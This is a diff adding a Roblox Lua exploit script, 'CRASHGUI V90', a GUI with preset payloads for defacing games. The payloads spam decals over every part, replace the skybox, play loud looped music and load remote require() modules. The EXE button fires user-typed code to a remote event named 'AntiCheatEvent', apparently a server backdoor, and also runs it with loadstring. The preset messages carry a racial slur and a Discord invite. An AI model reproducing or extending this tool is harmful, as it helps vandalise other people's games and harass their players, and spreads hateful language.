@@ -1,0 +1,319 @@
+--[=[
+ d888b  db    db d888888b      .d888b.      db      db    db  .d8b.  
+88' Y8b 88    88   `88'        VP  `8D      88      88    88 d8' `8b 
+88      88    88    88            odD'      88      88    88 88ooo88 
+88  ooo 88    88    88          .88'        88      88    88 88~~~88 
+88. ~8~ 88b  d88   .88.        j88.         88booo. 88b  d88 88   88    @uniquadev
+ Y888P  ~Y8888P' Y888888P      888888D      Y88888P ~Y8888P' YP   YP  CONVERTER 
+designed using localmaze gui creator
+]=]
+
+local LMG2L = {};
+
+local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+local pgui = player:WaitForChild("PlayerGui")
+
+-- ScreenGui
+LMG2L["ScreenGui_1"] = Instance.new("ScreenGui", pgui)
+LMG2L["ScreenGui_1"]["ZIndexBehavior"] = Enum.ZIndexBehavior.Sibling
+
+-- ScrollingFrame
+LMG2L["ScrollingFrame_2"] = Instance.new("ScrollingFrame", LMG2L["ScreenGui_1"])
+LMG2L["ScrollingFrame_2"]["Active"] = true
+LMG2L["ScrollingFrame_2"]["BorderSizePixel"] = 0
+LMG2L["ScrollingFrame_2"]["BackgroundColor3"] = Color3.fromRGB(12, 99, 255)
+LMG2L["ScrollingFrame_2"]["Size"] = UDim2.new(0, 276, 0, 492)
+LMG2L["ScrollingFrame_2"]["Position"] = UDim2.new(0, 168, 0, -10)
+
+-- Title Label
+LMG2L["TextLabel_4"] = Instance.new("TextLabel", LMG2L["ScrollingFrame_2"])
+LMG2L["TextLabel_4"]["BorderSizePixel"] = 0
+LMG2L["TextLabel_4"]["TextSize"] = 18
+LMG2L["TextLabel_4"]["BackgroundColor3"] = Color3.fromRGB(255, 0, 0)
+LMG2L["TextLabel_4"]["Size"] = UDim2.new(0, 260, 0, 38)
+LMG2L["TextLabel_4"]["Text"] = [[CRASHGUI V90]]
+
+-- TextBox (the big one at the bottom)
+LMG2L["TextBox_b"] = Instance.new("TextBox", LMG2L["ScrollingFrame_2"])
+LMG2L["TextBox_b"]["BorderSizePixel"] = 0
+LMG2L["TextBox_b"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255)
+LMG2L["TextBox_b"]["Size"] = UDim2.new(0, 242, 0, 112)
+LMG2L["TextBox_b"]["Position"] = UDim2.new(0, 18, 0, 248)
+LMG2L["TextBox_b"]["Text"] = [[Thanks For Using CrashGUI! We Appreciate It!]]
+LMG2L["TextBox_b"]["ClearTextOnFocus"] = false
+LMG2L["TextBox_b"]["MultiLine"] = true
+LMG2L["TextBox_b"]["TextWrapped"] = true
+
+-- Buttons
+LMG2L["TextButton_5"] = Instance.new("TextButton", LMG2L["TextLabel_4"]) -- Decal Spam
+LMG2L["TextButton_5"]["BorderSizePixel"] = 0
+LMG2L["TextButton_5"]["TextSize"] = 12
+LMG2L["TextButton_5"]["BackgroundColor3"] = Color3.fromRGB(0, 255, 8)
+LMG2L["TextButton_5"]["Size"] = UDim2.new(0, 92, 0, 66)
+LMG2L["TextButton_5"]["Text"] = [[Decal Spam]]
+LMG2L["TextButton_5"]["Position"] = UDim2.new(0, 0, 0, 38)
+
+LMG2L["TextButton_6"] = Instance.new("TextButton", LMG2L["ScrollingFrame_2"]) -- Skybox
+LMG2L["TextButton_6"]["BorderSizePixel"] = 0
+LMG2L["TextButton_6"]["TextSize"] = 12
+LMG2L["TextButton_6"]["BackgroundColor3"] = Color3.fromRGB(255, 221, 0)
+LMG2L["TextButton_6"]["Size"] = UDim2.new(0, 96, 0, 66)
+LMG2L["TextButton_6"]["Text"] = [[Skybox]]
+LMG2L["TextButton_6"]["Position"] = UDim2.new(0, 92, 0, 38)
+
+LMG2L["TextButton2_3"] = Instance.new("TextButton", LMG2L["ScrollingFrame_2"]) -- Hint
+LMG2L["TextButton2_3"]["BorderSizePixel"] = 0
+LMG2L["TextButton2_3"]["TextSize"] = 12
+LMG2L["TextButton2_3"]["BackgroundColor3"] = Color3.fromRGB(255, 26, 71)
+LMG2L["TextButton2_3"]["Size"] = UDim2.new(0, 72, 0, 66)
+LMG2L["TextButton2_3"]["Text"] = [[Hint]]
+LMG2L["TextButton2_3"]["Position"] = UDim2.new(0, 188, 0, 38)
+
+LMG2L["TextButton_7"] = Instance.new("TextButton", LMG2L["ScrollingFrame_2"]) -- Happy Hub SS
+LMG2L["TextButton_7"]["BorderSizePixel"] = 0
+LMG2L["TextButton_7"]["TextSize"] = 10
+LMG2L["TextButton_7"]["BackgroundColor3"] = Color3.fromRGB(120, 184, 255)
+LMG2L["TextButton_7"]["Size"] = UDim2.new(0, 92, 0, 64)
+LMG2L["TextButton_7"]["Text"] = [[Happy Hub SS]]
+LMG2L["TextButton_7"]["Position"] = UDim2.new(0, 0, 0, 104)
+
+LMG2L["TextButton_8"] = Instance.new("TextButton", LMG2L["ScrollingFrame_2"]) -- Polaria
+LMG2L["TextButton_8"]["BorderSizePixel"] = 0
+LMG2L["TextButton_8"]["TextSize"] = 10
+LMG2L["TextButton_8"]["BackgroundColor3"] = Color3.fromRGB(255, 226, 183)
+LMG2L["TextButton_8"]["Size"] = UDim2.new(0, 96, 0, 64)
+LMG2L["TextButton_8"]["Text"] = [[Polaria]]
+LMG2L["TextButton_8"]["Position"] = UDim2.new(0, 92, 0, 104)
+
+LMG2L["TextButton_9"] = Instance.new("TextButton", LMG2L["ScrollingFrame_2"]) -- Gojo
+LMG2L["TextButton_9"]["BorderSizePixel"] = 0
+LMG2L["TextButton_9"]["BackgroundColor3"] = Color3.fromRGB(255, 156, 10)
+LMG2L["TextButton_9"]["Size"] = UDim2.new(0, 72, 0, 64)
+LMG2L["TextButton_9"]["Text"] = [[Gojo]]
+LMG2L["TextButton_9"]["Position"] = UDim2.new(0, 188, 0, 104)
+
+LMG2L["TextButton_a"] = Instance.new("TextButton", LMG2L["ScrollingFrame_2"]) -- Destroy
+LMG2L["TextButton_a"]["BorderSizePixel"] = 0
+LMG2L["TextButton_a"]["TextSize"] = 10
+LMG2L["TextButton_a"]["BackgroundColor3"] = Color3.fromRGB(210, 123, 255)
+LMG2L["TextButton_a"]["Size"] = UDim2.new(0, 260, 0, 68)
+LMG2L["TextButton_a"]["Text"] = [[Destroy (Only For Emergency)]]
+LMG2L["TextButton_a"]["Position"] = UDim2.new(0, 0, 0, 168)
+
+-- EXE and Clear buttons inside TextBox
+LMG2L["TextButton_c"] = Instance.new("TextButton", LMG2L["TextBox_b"]) -- EXE
+LMG2L["TextButton_c"]["BorderSizePixel"] = 0
+LMG2L["TextButton_c"]["TextSize"] = 12
+LMG2L["TextButton_c"]["BackgroundColor3"] = Color3.fromRGB(255, 0, 0)
+LMG2L["TextButton_c"]["Size"] = UDim2.new(0, 86, 0, 44)
+LMG2L["TextButton_c"]["Text"] = [[EXE]]
+LMG2L["TextButton_c"]["Position"] = UDim2.new(0, 2, 0, 144)
+
+LMG2L["TextButton_d"] = Instance.new("TextButton", LMG2L["TextBox_b"]) -- Clear
+LMG2L["TextButton_d"]["BorderSizePixel"] = 0
+LMG2L["TextButton_d"]["TextSize"] = 12
+LMG2L["TextButton_d"]["BackgroundColor3"] = Color3.fromRGB(255, 0, 0)
+LMG2L["TextButton_d"]["Size"] = UDim2.new(0, 76, 0, 44)
+LMG2L["TextButton_d"]["Text"] = [[Clear]]
+LMG2L["TextButton_d"]["Position"] = UDim2.new(0, 106, 0, 144)
+
+LMG2L["UICorner_e"] = Instance.new("UICorner", LMG2L["ScrollingFrame_2"])
+
+-- Reference to the TextBox for easy access
+local input = LMG2L["TextBox_b"]
+
+-- Functionality for each button
+LMG2L["TextButton_5"].MouseButton1Click:Connect(function() -- Decal Spam
+    input.Text = [[function exPro(root)
+	for _, v in pairs(root:GetChildren()) do
+		if v:IsA("Decal") and v.Texture ~= "http://www.roblox.com/asset/?id=72400286520663" then
+			v.Parent = nil
+		elseif v:IsA("BasePart") then
+			v.Material = "Plastic"
+			v.Transparency = 0
+			local One = Instance.new("Decal", v)
+			local Two = Instance.new("Decal", v)
+			local Three = Instance.new("Decal", v)
+			local Four = Instance.new("Decal", v)
+			local Five = Instance.new("Decal", v)
+			local Six = Instance.new("Decal", v)
+			One.Texture = "http://www.roblox.com/asset/?id=79855429469662"
+			Two.Texture = "http://www.roblox.com/asset/?id=79855429469662"
+			Three.Texture = "http://www.roblox.com/asset/?id=79855429469662"
+			Four.Texture = "http://www.roblox.com/asset/?id=79855429469662"
+			Five.Texture = "http://www.roblox.com/asset/?id=79855429469662"
+			Six.Texture = "http://www.roblox.com/asset/?id=79855429469662"
+			One.Face = "Front"
+			Two.Face = "Back"
+			Three.Face = "Right"
+			Four.Face = "Left"
+			Five.Face = "Top"
+			Six.Face = "Bottom"
+		end
+		exPro(v)
+	end
+end
+function asdf(root)
+	for _, v in pairs(root:GetChildren()) do
+		asdf(v)
+	end
+end
+exPro(game.Workspace)
+asdf(game.Workspace)]]
+end)
+
+LMG2L["TextButton_6"].MouseButton1Click:Connect(function() -- Skybox
+    input.Text = [[local lighting = game:GetService("Lighting")
+lighting:ClearAllChildren()
+local sky = Instance.new("Sky", lighting)
+sky.SkyboxBk = "rbxassetid://79855429469662"
+sky.SkyboxFt = "rbxassetid://79855429469662"
+sky.SkyboxLf = "rbxassetid://79855429469662"
+sky.SkyboxRt = "rbxassetid://79855429469662"
+sky.SkyboxUp = "rbxassetid://79855429469662"
+sky.SkyboxDn = "rbxassetid://79855429469662"]]
+end)
+
+LMG2L["TextButton2_3"].MouseButton1Click:Connect(function() -- Hint
+    input.Text = [[local m = Instance.new("Message", workspace)
+m.Text = "THIS GAME GOT FUCKED BY TEAM SYS NIGGERS! || DISC INVITE:disc.gg/RnmtRhsQGf ||" 
+wait(3)
+m:Destroy()]]
+end)
+
+LMG2L["TextButton_7"].MouseButton1Click:Connect(function() -- Happy Hub SS
+    input.Text = [[require(135231466738957):Hload("YoNameHere")]]
+end)
+
+LMG2L["TextButton_8"].MouseButton1Click:Connect(function() -- Polaria
+    input.Text = [[require(79176073803733).Pload("usernamehere")]]
+end)
+
+LMG2L["TextButton_a"].MouseButton1Click:Connect(function() -- Destroy (Emergency)
+    input.Text = [[local skyId = "116593826799256"
+local musicId = "72089843969979"
+
+local lighting = game:GetService("Lighting")
+lighting:ClearAllChildren()
+
+local sky = Instance.new("Sky", lighting)
+sky.SkyboxBk = "rbxassetid://" .. skyId
+sky.SkyboxDn = "rbxassetid://" .. skyId
+sky.SkyboxFt = "rbxassetid://" .. skyId
+sky.SkyboxLf = "rbxassetid://" .. skyId
+sky.SkyboxRt = "rbxassetid://" .. skyId
+sky.SkyboxUp = "rbxassetid://" .. skyId
+
+local soundService = game:GetService("SoundService")
+
+local existingSound = soundService:FindFirstChild("CoolkiddMusic")
+if existingSound then
+	if existingSound.IsPlaying then
+		existingSound:Stop()
+	end
+	existingSound:Destroy()
+end
+
+local newSound = Instance.new("Sound")
+newSound.Name = "CoolkiddMusic"
+newSound.SoundId = "rbxassetid://" .. musicId
+newSound.Volume = 10
+newSound.Looped = true
+newSound.PlaybackSpeed = 0.2
+newSound.Parent = soundService
+newSound:Play()
+
+for _, part in pairs(workspace:GetDescendants()) do
+	if part:IsA("BasePart") then
+		local decal = Instance.new("Decal", part)
+		decal.Texture = "rbxassetid://" .. skyId
+		decal.Face = Enum.NormalId.Top
+	end
+end
+
+local function applyEffects(player)
+	local function onChar(char)
+		local head = char:WaitForChild("Head", 5)
+		if head then
+			if head:FindFirstChild("CoolkiddTag") then
+				head.CoolkiddTag:Destroy()
+			end
+			if head:FindFirstChild("CoolkiddParticles") then
+				head.CoolkiddParticles:Destroy()
+			end
+
+			local billboard = Instance.new("BillboardGui", head)
+			billboard.Name = "CoolkiddTag"
+			billboard.Size = UDim2.new(0, 200, 0, 50)
+			billboard.StudsOffset = Vector3.new(0, 2, 0)
+			billboard.AlwaysOnTop = true
+
+			local textLabel = Instance.new("TextLabel", billboard)
+			textLabel.Size = UDim2.new(1, 0, 1, 0)
+			textLabel.BackgroundTransparency = 1
+			textLabel.Text = "crash89"
+			textLabel.TextColor3 = Color3.new(1, 0, 0)
+			textLabel.TextStrokeTransparency = 0
+			textLabel.Font = Enum.Font.Arcade
+			textLabel.TextScaled = true
+
+			pe = Instance.new("ParticleEmitter",game.Players.LocalPlayer.Character.Torso)
+			pe.Texture = "http://www.roblox.com/asset/?id=116593826799256"
+			pe.VelocitySpread = 5
+		end
+	end
+end
+
+-- Hint Discord --
+local m = Instance.new("Hint", workspace)
+m.Text = "THIS GAME GOT FUCKED BY TEAM SYS NIGGERS! || DISC INVITE:disc.gg/RnmtRhsQGf ||" 
+wait(90000)
+m:Destroy()]]
+end)
+
+-- EXE Button Functionality
+LMG2L["TextButton_c"].MouseButton1Click:Connect(function()
+    local code = input.Text
+    if code == "" or code:match("^%s*$") then
+        return
+    end
+    
+    local ReplicatedStorage = game:GetService("ReplicatedStorage")
+    local event = ReplicatedStorage:FindFirstChild("AntiCheatEvent")
+    
+    if event then
+        local attempts = 3
+        for i = 1, attempts do
+            local success, err = pcall(function()
+                event:FireServer(code)
+            end)
+            
+            if success then
+                break
+            else
+                warn("[Void] Attempt " .. i .. " failed: " .. tostring(err))
+                if i == attempts then
+                    warn("[Void] Failed to execute after " .. attempts .. " attempts.")
+                end
+                task.wait(0.5)
+            end
+        end
+    else
+        warn("[Void] AntiCheatEvent not found in ReplicatedStorage")
+    end
+    
+    local f, err = loadstring(code)
+    if f then
+        spawn(f)
+    else
+        warn("[Void] Loadstring failed: " .. err)
+    end
+end)
+
+-- Clear Button
+LMG2L["TextButton_d"].MouseButton1Click:Connect(function()
+    input.Text = ""
+end)
+
+return LMG2L["ScreenGui_1"]
